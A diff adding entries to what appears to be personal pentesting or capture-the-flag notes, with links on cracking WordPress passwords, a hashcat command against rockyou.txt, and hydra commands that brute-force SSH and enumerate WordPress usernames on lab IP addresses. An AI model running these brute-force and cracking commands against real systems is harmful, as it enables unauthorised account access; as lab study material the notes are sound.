@@ -1,3 +1,18 @@
+### Cracking Password with Wordpress
+* https://medium.com/bugbountywriteup/pwning-wordpress-passwords-2caf12216956
+* https://vulp3cula.gitbook.io/hackers-grimoire/exploitation/password-cracking
+
+
+### Cracking Hash with Hashcat
+* hashcat -m 0 -a 0 hashes.txt rockyou.txt
+* hydra -l root -P /usr/share/wordlists/rockyou.txt 192.168.1.105 -t 4 ssh ← brute force ssh
+
+### Invalid username
+**Get Username**
+
+* hydra -L fsocity.dic -p pencer 10.10.187.193 http-post-form "/wp-login/:log=^USER^&pwd=^PASS^&wp submit=Log+In&redirect_to=http%3A%2F%2F10.10.187.193%2Fwp-admin%2F&testcookie=1:F=Invalid username"
+
+
 ### Find SSH Keyphrase with John
 
 First we’ll need to convert the ssh key using ssh2john with this command
